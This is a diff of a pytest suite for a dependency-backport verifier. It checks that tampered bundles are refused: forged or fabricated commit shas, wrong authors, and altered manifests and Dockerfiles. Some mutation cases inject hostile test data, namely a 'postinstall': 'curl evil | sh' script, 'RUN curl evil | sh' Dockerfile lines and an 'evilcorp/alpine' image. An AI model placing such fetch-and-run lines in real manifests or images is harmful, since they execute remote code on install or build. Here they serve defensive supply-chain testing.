@@ -9,31 +9,37 @@ from pathlib import Path
 
 import pytest
 from conftest import IDENTITY
-from sim import Sim
+from sim import Sim, package
 from worlds import vuln
 
-from sca.backport import bumps, bundle, candidates, files, gitrepo, picks, publish, verify
+from sca.backport import bumps, bundle, candidates, files, gitrepo, image, picks, publish, verify
 from sca.backport.policy import Policy
 from sca.backport.publish import PublishGit
-from sca.backport.verify import InfraError, Refusal
+from sca.backport.verify import Identity, InfraError, Refusal
 
 WRAPPER = "gradle/wrapper/gradle-wrapper.properties"
 GRADLE = "distributionUrl=https\\://services.gradle.org/distributions/gradle-{v}-bin.zip\ndistributionSha256Sum={sha}\n"
 MALLORY = "Mallory <mallory@example.com>"
+WEB = "web/package.json"
+APP = Identity("sca-app", 42)
 
 
 class World:
-    """The artifact of one run (stack: the pick of the dev commit, the bump of ``other``, the image commit) and a work repo to rebuild it."""
+    """The artifact of one run (stack: the pick of the dev commit, which changes two manifests, the bump of ``other``, the image commit) and a
+    work repo to rebuild it. ``fork`` is the merge-base of Base and Dev."""
 
     def __init__(self, tmp: Path) -> None:
         self.tmp, self.n = tmp, 0
         (tmp / "sim").mkdir()
         self.sim = sim = Sim(tmp / "sim", image_lane=True)
         sim.set_findings([sim.os_vuln(), vuln("CVE-1", fixed="4.17.21"), vuln("CVE-2", pkg="other", fixed="1.1.0")])
-        sim.origin.git("checkout", "-q", "release-1.2")  # Base carries a wrapper, so that a wrapper change has a before
-        sim.origin.commit("wrapper", {WRAPPER: GRADLE.format(v="7.0", sha="a" * 64)})
+        self.fork = sim.origin.commit("web", {WEB: package("4.17.15")["package.json"]})  # on Dev and Base: the dev commit changes two files
+        sim.origin.git("checkout", "-q", "release-1.2")
+        sim.origin.git("merge", "-q", "--ff-only", "development")
+        sim.origin.commit("wrapper", {WRAPPER: GRADLE.format(v="7.0", sha="a" * 64)})  # Base carries a wrapper, so that a wrapper change has a before
         sim.origin.git("checkout", "-q", "development")
-        self.dev = sim.dev("4.17.21")
+        self.dev = sim.origin.commit("bump lodash", {**package("4.17.21"), WEB: package("4.17.21")["package.json"]})
+        sim.sync()
         self.doc = sim.run()
         self.base, self.path = self.doc["base"]["sha"], sim.out / "stack.bundle"
         self.work = tmp / "work"
@@ -70,22 +76,45 @@ class World:
             parent = self.git("hash-object", "-t", "commit", "-w", "--stdin", input=(head + c["message"]).encode("utf-8", "surrogateescape"))
         return self.bundle(parent)
 
-    def bundle(self, tip: str) -> Path:
+    def bundle(self, tip: str, carry: str | None = None) -> Path:
+        """The bundle of the work branch; ``carry``: a commit whose objects the pack also holds while the header names no ref for it."""
         self.git("update-ref", f"refs/heads/{picks.BRANCH}", tip)
         path = self.tmp / f"stack{self.n}.bundle"
-        self.git("bundle", "create", str(path), picks.BRANCH, f"^{self.base}")
+        if carry:
+            self.git("update-ref", "refs/heads/carried", carry)
+        self.git("bundle", "create", str(path), picks.BRANCH, *(["carried"] if carry else []), f"^{self.base}")
+        data = path.read_bytes()
+        end = data.index(b"\n\n")
+        path.write_bytes(b"\n".join(line for line in data[:end].split(b"\n") if not line.endswith(b" refs/heads/carried")) + data[end:])
         return path
 
-    def verified(self, path: Path, doc: dict | None = None) -> verify.Verified:
+    def scratch(self) -> PublishGit:
         self.n += 1
-        g = PublishGit.clone(str(self.sim.origin.path), self.tmp / f"scratch{self.n}")
-        tip = bundle.unpack(g, path, self.base)
-        return verify.verify(g, doc or self.doc, verify.read(g, self.base, tip), dev_sha=self.dev, policy=Policy())
+        return PublishGit.clone(str(self.sim.origin.path), self.tmp / f"scratch{self.n}")
 
-    def refused(self, path: Path, doc: dict | None = None) -> str:
+    def verified(self, path: Path, doc: dict | None = None, dev: str | None = None, app: Identity | None = None) -> verify.Verified:
+        g = self.scratch()
+        tip = bundle.unpack(g, path, self.base, dev_sha=dev or self.dev)
+        return verify.verify(g, doc or self.doc, verify.read(g, self.base, tip), dev_sha=dev or self.dev, policy=Policy(), app=app)
+
+    def refused(self, path: Path, doc: dict | None = None, dev: str | None = None, app: Identity | None = None) -> str:
         with pytest.raises(Refusal) as error:
-            self.verified(path, doc)
+            self.verified(path, doc, dev, app)
         return error.value.rule
+
+    def side(self, name: str, *steps: tuple[dict, str]) -> str:
+        """Commits ``(files, author)`` on a new origin branch from the dev commit (another history of Dev); the last sha."""
+        o = self.sim.origin
+        o.git("checkout", "-q", "-b", name, self.dev)
+        for changes, author in steps:
+            for path, content in changes.items():
+                (o.path / path).parent.mkdir(parents=True, exist_ok=True)
+                (o.path / path).write_text(content)  # as ``GitRepo.commit`` writes
+            o.git("add", "-A")
+            o.git("commit", "-q", "--author", author, "-m", f"step of {name}")
+        sha = o.git("rev-parse", "HEAD")
+        o.git("checkout", "-q", "development")
+        return sha
 
 
 @pytest.fixture(scope="module")
@@ -96,10 +125,13 @@ def world(tmp_path_factory) -> World:
 def test_the_artifact_and_its_rebuild_verify(world):
     """The positive control of every row: the job's own bundle, and the same commits rebuilt by the harness, pass."""
     assert [verify.kind(c) for c in world.commits] == ["pick", "bump", "image"] and len(world.doc["stack"]) == 3
+    assert {e.path for e in world.commits[0].entries} == {"package.json", WEB} and {e.path for e in world.commits[1].entries} == {"package.json", WEB}
     for path in (world.path, world.build(world.stack())):
-        done = world.verified(path)
+        done = world.verified(path, app=APP)
         assert done.base == world.base and [c.message for c in done.commits] == [c.message for c in world.commits]
         assert [c.tree for c in done.commits] == [c.tree for c in world.commits]
+        assert all(c.author_date and c.committer_date for c in done.commits)
+    assert {c.author_date for c in world.verified(world.build(world.stack())).commits} == {"2023-11-14T22:13:20+00:00"}
 
 
 def edit(c: dict, old: str, new: str) -> dict:
@@ -124,6 +156,31 @@ def moved_out(w, s):
 
 def two_picks(w, s):
     return [edit(s[0], "\nBackport-lane: deps", f"\n(dependency part of commit {w.dev})\nBackport-lane: deps"), s[1], s[2]], None
+
+
+def cite(w, s, sha: str, how: str = "full") -> tuple[list[dict], dict]:
+    """The pick names ``sha`` (``full`` or ``part``) in its trailer and in the document's stack."""
+    trailer = "(cherry picked from commit" if how == "full" else "(dependency part of commit"
+    return [edit(s[0], f"(cherry picked from commit {w.dev})", f"{trailer} {sha})"), s[1], s[2]], {**w.doc, "stack": [f"{sha}:{how}", *w.doc["stack"][1:]]}
+
+
+def retrail(w, s, i: int, new: str) -> tuple[list[dict], dict]:
+    """Commit ``i`` names the stack id ``new`` instead of its own, in its trailer and in the document."""
+    old = w.doc["stack"][i]
+    return [edit(c, old, new) if n == i else c for n, c in enumerate(s)], {**w.doc, "stack": [new if n == i else x for n, x in enumerate(w.doc["stack"])]}
+
+
+def text(w, c: dict, path: str) -> str:
+    return w.git("cat-file", "blob", c["changes"][path][1])
+
+
+def docker(w, s, change) -> tuple[list[dict], None]:
+    """The image commit with its Dockerfile text passed through ``change``."""
+    return [s[0], s[1], add(w, s[2], "Dockerfile", change(text(w, s[2], "Dockerfile")))], None
+
+
+def manifest(**deps: str) -> str:
+    return package(deps.pop("lodash", "4.17.21"), deps.pop("other", "1.1.0"))["package.json"].replace("}}", "}" + "".join(f', "{k}": {v}' for k, v in deps.items()) + "}")
 
 
 def wrapper(v: str, sha: str, host: str = "services.gradle.org") -> str:
@@ -156,6 +213,41 @@ ROWS = {
         "the wrapper sha256 unchanged": lambda w, s: ([s[0], add(w, s[1], WRAPPER, wrapper("8.0", "a" * 64)), s[2]], None),
         "the wrapper deleted": lambda w, s: ([s[0], {**s[1], "changes": {**s[1]["changes"], WRAPPER: None}}, s[2]], None),
     },
+    "pick": {
+        "a hunk changed": lambda w, s: ([add(w, s[0], "package.json", package("4.17.22")["package.json"]), s[1], s[2]], None),
+        "a second dependency file added": lambda w, s: ([add(w, s[0], "requirements.txt", "flask==2.0.1\n"), s[1], s[2]], None),
+        "a file of the dev commit left out": lambda w, s: ([{**s[0], "changes": {"package.json": s[0]["changes"]["package.json"]}}, s[1], s[2]], None),
+        "a part pick with a changed hunk": lambda w, s: (lambda c, d: ([add(w, c[0], WEB, package("4.17.22")["package.json"]), *c[1:]], d))(*cite(w, s, w.dev, "part")),
+        "a file deleted instead of changed": lambda w, s: ([{**s[0], "changes": {**s[0]["changes"], WEB: None}}, s[1], s[2]], None),
+        "a lockfile the dev commit does not touch": lambda w, s: ([add(w, s[0], "package-lock.json", "{}\n"), s[1], s[2]], None),
+    },
+    "pick-not-candidate": {
+        "a fabricated sha": lambda w, s: cite(w, s, "e" * 40),
+        "a sha outside merge-base..dev (the merge-base)": lambda w, s: cite(w, s, w.fork),
+        "a commit of Base": lambda w, s: cite(w, s, w.base),
+    },
+    "bump": {
+        "an extra manifest key changed": lambda w, s: ([s[0], add(w, s[1], "package.json", manifest(scripts='{"postinstall": "curl evil | sh"}')), s[2]], None),
+        "another dependency changed": lambda w, s: ([s[0], add(w, s[1], "package.json", manifest(lodash="4.17.22")), s[2]], None),
+        "a manifest of another ecosystem": lambda w, s: ([s[0], add(w, s[1], "requirements.txt", "flask==2.0.1\n"), s[2]], None),
+        "a lockfile no declaration has": lambda w, s: ([s[0], add(w, s[1], "package-lock.json", "{}\n"), s[2]], None),
+        "a declaration left as it was": lambda w, s: ([s[0], {**s[1], "changes": {"package.json": s[1]["changes"]["package.json"]}}, s[2]], None),
+        "wrong from version": lambda w, s: retrail(w, s, 1, "other@1.0.1>1.1.0"),
+        "to not above from": lambda w, s: retrail(w, s, 1, "other@1.0.0>0.9.0"),
+        "to equal to from": lambda w, s: retrail(w, s, 1, "other@1.0.0>1.0.0"),
+        "to in another major": lambda w, s: retrail(w, s, 1, "other@1.0.0>2.0.0"),
+        "another package named": lambda w, s: retrail(w, s, 1, "lodash@4.17.21>4.17.22"),
+    },
+    "image": {
+        "a line that is not FROM changed": lambda w, s: docker(w, s, lambda t: t + "RUN curl evil | sh"),
+        "a line added": lambda w, s: docker(w, s, lambda t: t + "RUN curl evil | sh\n"),
+        "image name changed": lambda w, s: docker(w, s, lambda t: t.replace("FROM alpine:", "FROM evilcorp/alpine:")),
+        "the name written another way": lambda w, s: docker(w, s, lambda t: t.replace("FROM alpine:", "FROM docker.io/library/alpine:")),
+        "tag minor changed": lambda w, s: docker(w, s, lambda t: t.replace("alpine:3.21@", "alpine:3.22@")),
+        "a word after the reference": lambda w, s: docker(w, s, lambda t: t.replace("\n", " AS evil\n", 1)),
+        "trailer digest absent from the line": lambda w, s: retrail(w, s, 2, "Dockerfile@sha256:" + "9" * 64),
+        "a second Dockerfile": lambda w, s: ([s[0], s[1], add(w, s[2], "Dockerfile.dev", "FROM alpine:3.21\n")], None),
+    },
     "identity": {
         "pick author not the dev author": lambda w, s: ([{**s[0], "author": MALLORY}, s[1], s[2]], None),
         "pick authored by the backport": lambda w, s: ([{**s[0], "author": bumps.AUTHOR}, s[1], s[2]], None),
@@ -181,6 +273,64 @@ ROWS = {
 def test_a_mutated_artifact_is_refused_with_the_rule_slug(world, rule, case):
     commits, doc = ROWS[rule][case](world, world.stack())
     assert world.refused(world.build(commits), doc) == rule
+
+
+def lodash(version: str) -> dict:
+    return {"package.json": package(version)["package.json"], WEB: package(version)["package.json"]}
+
+
+def test_a_full_pick_that_drops_a_non_dependency_path_is_refused_and_its_part_pick_passes(world):
+    """The dev commit (on another history of Dev) also changes a source file: a ``full`` pick of its dependency paths is refused, the
+    ``part`` pick of the same paths verifies (the positive control of the per-path patch-id rule for ``part``)."""
+    dev = world.side("with-source", (lodash("4.17.15"), "Dev <dev@example.com>"), ({**lodash("4.17.21"), "src/index.js": "x\n"}, "Dev <dev@example.com>"))
+    full = cite(world, world.stack(), dev)
+    assert world.refused(world.build(full[0]), full[1], dev=dev) == "pick"
+    part = cite(world, world.stack(), dev, "part")
+    assert world.verified(world.build(part[0]), part[1], dev=dev).commits
+
+
+@pytest.mark.parametrize("author", [bumps.AUTHOR, APP.author, "Somebody <42+sca-app[bot]@users.noreply.github.com>", None])
+def test_a_dev_commit_by_the_backport_itself_is_refused(world, author):
+    """A pick of a dev commit authored by the App, the bump author or the image author (by name or by email) is refused; a person's (None:
+    Erin) verifies."""
+    who = author or "Erin <erin@example.com>"
+    dev = world.side(f"by-{len(world.sim.origin.git('branch', '--list', 'by-*').split())}", (lodash("4.17.15"), "Dev <dev@example.com>"), (lodash("4.17.21"), who))
+    commits, doc = cite(world, world.stack(), dev)
+    commits[0] = edit({**commits[0], "author": who}, "Co-authored-by: Dev <dev@example.com>", f"Co-authored-by: {who}")
+    if author is None:
+        assert world.verified(world.build(commits), doc, dev=dev, app=APP).commits
+    else:
+        assert world.refused(world.build(commits), doc, dev=dev, app=APP) == "identity"
+
+
+def test_a_forged_dev_commit_carried_by_the_bundle_is_not_a_candidate(world):
+    """The bundle's pack carries a commit with the dev commit's change on Base (no ref names it) and the pick cites it: it is in the
+    scratch clone after the unpack, yet it is not in Dev's history: ``pick-not-candidate``."""
+    s = world.stack()
+    forged = world.git("commit-tree", world.commits[0].tree, "-p", world.base, "-m", "bump lodash")
+    commits, doc = cite(world, s, forged)
+    world.build(commits)
+    path = world.bundle(world.git("rev-parse", picks.BRANCH), carry=forged)
+    g = world.scratch()
+    tip = bundle.unpack(g, path, world.base, dev_sha=world.dev)
+    assert g.raw("cat-file", "-e", forged).returncode == 0
+    with pytest.raises(Refusal) as error:
+        verify.verify(g, doc, verify.read(g, world.base, tip), dev_sha=world.dev, policy=Policy())
+    assert error.value.rule == "pick-not-candidate"
+
+
+@pytest.mark.parametrize(("old", "new", "ok"), [
+    ("1.2.3", "1.2.3", True), ("1.2.3", "1.2.9", True), ("1.2.3-alpine", "1.2.10-alpine", True), ("3.21", "3.21", True), ("latest", "latest", True),
+    ("1.2.3", "1.2.2", False), ("1.2.3", "1.3.0", False), ("1.2.3", "2.2.3", False), ("1.2.3-alpine", "1.2.4", False), ("1.2.3", "1.2.4-alpine", False),
+    ("3.21", "3.22", False), ("latest", "1.2.3", False)])
+def test_the_patch_tag_rule(old, new, ok):
+    assert verify.patch_tag(old, new) is ok
+
+
+def test_commit_dates_read_as_iso_8601():
+    assert verify.when(b"A <a@a> 1700000000 +0530") == "2023-11-15T03:43:20+05:30"
+    assert verify.when(b"A <a@a> 0 -0100") == "1969-12-31T23:00:00-01:00"
+    assert [verify.when(x) for x in (b"A <a@a>", b"A <a@a> x +0000", b"A <a@a> 1 +2500", b"A <a@a> 999999999999 +0000")] == ["", "", "", ""]
 
 
 def test_a_declared_commit_encoding_is_refused(world):
